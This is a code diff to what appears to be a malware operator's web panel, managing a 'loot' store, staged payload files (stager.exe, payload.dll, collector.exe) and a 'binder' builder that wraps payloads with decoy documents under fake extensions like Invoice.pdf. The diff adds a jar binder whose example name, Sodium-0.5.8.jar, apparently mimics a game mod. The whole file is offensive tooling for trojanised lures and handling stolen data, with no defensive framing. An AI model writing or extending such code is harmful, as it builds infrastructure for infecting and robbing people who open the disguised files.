@@ -38,13 +38,14 @@ LOOT = Path("/srv/payload/loot")
 LOG = ROOT / "logs" / "last-rotate.log"
 ROTATE = ROOT / "tools" / "rotate.sh"
 BUILD_BINDER = ROOT / "tools" / "build_binder.sh"
+BUILD_JAR_BINDER = ROOT / "tools" / "build_jar_binder.sh"
 DECOYS = ROOT / "decoys"
 PATTERN = re.compile(r"^rbh-[0-9]{8}-[0-9]{4}$")
 LOOT_BUILD_RE = re.compile(r"^rbh-[0-9]{8}-[0-9]{4}$")
 LOOT_SERIAL_RE = re.compile(r"^[0-9A-Fa-f]{8}$")
 LOOT_STAMP_RE = re.compile(r"^[0-9]{8}_[0-9]{6}$")
 FILES = {"stage1.bin", "stage2.bin", "host.exe", "payload.dll", "stager.exe", "manifest.txt", "collector.exe"}
-BINDER_TYPES = {"pdf", "docx", "xlsx", "pptx", "png", "scr"}
+BINDER_TYPES = {"pdf", "docx", "xlsx", "pptx", "png", "scr", "jar"}
 LOOT_MAGIC = b"LOOT01"
 LOOT_NONCE_LEN = 12
 LOOT_TAG_LEN = 16
@@ -565,12 +566,14 @@ def binders_build():
     decoy = request.files.get("decoy")
     btype = request.form.get("type", "")
     name = (request.form.get("name") or "").strip()
-    if not decoy or not decoy.filename:
-        error = "No decoy file uploaded."
-    elif btype not in BINDER_TYPES:
+    if btype not in BINDER_TYPES:
         error = "Unknown binder type."
+    elif btype != "jar" and (not decoy or not decoy.filename):
+        error = "No decoy file uploaded."
     elif not name or "." not in name:
         error = "Display name needs a fake extension, e.g. Invoice.pdf."
+    elif btype == "jar" and not name.lower().endswith(".jar"):
+        error = "Jar binder display name must end in .jar, e.g. Sodium-0.5.8.jar."
     elif "/" in name or "\\" in name or "\x00" in name:
         error = "Invalid display name."
 
@@ -585,14 +588,20 @@ def binders_build():
         # Decoy lands under a fresh uuid so operator uploads never collide.
         udir = DECOYS / uuid.uuid4().hex
         udir.mkdir(parents=True, exist_ok=True)
-        decoy_name = os.path.basename(decoy.filename)
-        decoy_path = udir / decoy_name
-        decoy.save(str(decoy_path))
+        decoy_path = ""
+        if decoy and decoy.filename:
+            decoy_name = os.path.basename(decoy.filename)
+            decoy_path = str(udir / decoy_name)
+            decoy.save(decoy_path)
 
-        proc = subprocess.run(
-            ["bash", str(BUILD_BINDER), "--type", btype,
-             "--decoy", str(decoy_path), "--name", name, "--build", build_id],
-            cwd=str(ROOT), capture_output=True, text=True, timeout=600)
+        if btype == "jar":
+            cmd = ["bash", str(BUILD_JAR_BINDER), "--name", name, "--build", build_id]
+            if decoy_path:
+                cmd += ["--decoy", decoy_path]
+        else:
+            cmd = ["bash", str(BUILD_BINDER), "--type", btype,
+                   "--decoy", decoy_path, "--name", name, "--build", build_id]
+        proc = subprocess.run(cmd, cwd=str(ROOT), capture_output=True, text=True, timeout=600)
         log = (proc.stdout + proc.stderr).strip()
         if proc.returncode != 0:
             error = "Binder build failed — see the log below."
